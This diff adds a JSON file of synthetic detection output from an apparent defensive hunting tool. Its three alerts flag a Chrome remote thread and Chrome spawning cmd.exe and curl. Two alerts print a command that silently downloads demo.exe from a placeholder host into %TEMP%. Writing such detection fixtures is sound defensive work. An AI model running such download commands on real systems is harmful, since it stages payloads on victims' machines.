@@ -1,0 +1,69 @@
+{
+  "schema": "bluemoon-defensive-hunt-v1",
+  "analysis_kind": "offline_heuristic_process_correlation",
+  "events_analyzed": 6,
+  "alerts_count": 3,
+  "alerts": [
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-REMOTE-THREAD",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T12:00:06.2500000Z",
+      "source_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "target_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "source_process_guid": "{SYNTH-RENDERER-0001}",
+      "target_process_guid": "{SYNTH-BROKER-0001}",
+      "start_module": "",
+      "start_function": "",
+      "reasons": [
+        "cross_process_remote_thread_into_browser",
+        "renderer_process_injected_browser_process"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T12:00:07.5000000Z",
+      "image": "C:\\Windows\\System32\\cmd.exe",
+      "parent_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "command_line": "cmd.exe /c curl -f -sS -o \"%TEMP%\\demo.exe\" \"https://example.invalid/demo.exe\"",
+      "process_guid": "{SYNTH-CMD-0001}",
+      "parent_process_guid": "{SYNTH-BROKER-0001}",
+      "lineage_toward_browser": [
+        "chrome.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T12:00:08.0000000Z",
+      "image": "C:\\Windows\\System32\\curl.exe",
+      "parent_image": "C:\\Windows\\System32\\cmd.exe",
+      "command_line": "curl.exe -f -sS -o \"%TEMP%\\demo.exe\" \"https://example.invalid/demo.exe\"",
+      "process_guid": "{SYNTH-CURL-0002}",
+      "parent_process_guid": "{SYNTH-CMD-0001}",
+      "lineage_toward_browser": [
+        "cmd.exe",
+        "chrome.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    }
+  ],
+  "telemetry_gaps_count": 0,
+  "telemetry_gaps": [],
+  "interpretation": "Browser-descendant execution and remote-thread heuristic only. This output does not prove CVE exploitation, sandbox escape, Windows privilege escalation, or compromise. Events listed in telemetry_gaps lacked sufficient parent, command-line, or timestamp context and must not be interpreted as confirmed benign."
+}
